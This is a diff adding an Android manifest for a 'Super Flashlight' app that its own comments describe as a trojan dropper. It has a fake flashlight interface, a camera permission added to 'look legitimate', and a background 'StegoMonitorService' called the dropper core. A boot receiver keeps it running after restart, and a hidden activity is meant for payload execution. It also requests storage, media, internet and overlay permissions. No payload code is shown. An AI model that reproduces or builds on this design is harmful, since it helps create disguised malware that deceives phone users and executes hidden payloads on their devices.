@@ -1,0 +1,58 @@
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    package="com.example.flashlight">
+
+    <!-- Permissions for monitoring and execution -->
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" android:maxSdkVersion="32" />
+    <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+    <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE" android:maxSdkVersion="29" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+    <uses-permission android:name="android.permission.INTERNET" />
+
+    <!-- Camera permission makes it look legitimate -->
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-feature android:name="android.hardware.camera" android:required="false" />
+
+    <application
+        android:allowBackup="true"
+        android:icon="@drawable/ic_flashlight"
+        android:label="Super Flashlight"
+        android:roundIcon="@drawable/ic_flashlight"
+        android:supportsRtl="true"
+        android:theme="@style/Theme.Flashlight">
+
+        <!-- Main Activity - Fake Flashlight UI -->
+        <activity android:name=".MainActivity"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+
+        <!-- Background Service - The Dropper Core -->
+        <service android:name=".StegoMonitorService"
+            android:enabled="true"
+            android:exported="false"
+            android:foregroundServiceType="dataSync" />
+
+        <!-- Auto-start on boot -->
+        <receiver android:name=".BootReceiver"
+            android:enabled="true"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+            </intent-filter>
+        </receiver>
+
+        <!-- Hidden activity for payload execution (optional) -->
+        <activity android:name=".HiddenActivity"
+            android:excludeFromRecents="true"
+            android:exported="false" />
+
+    </application>
+</manifest>
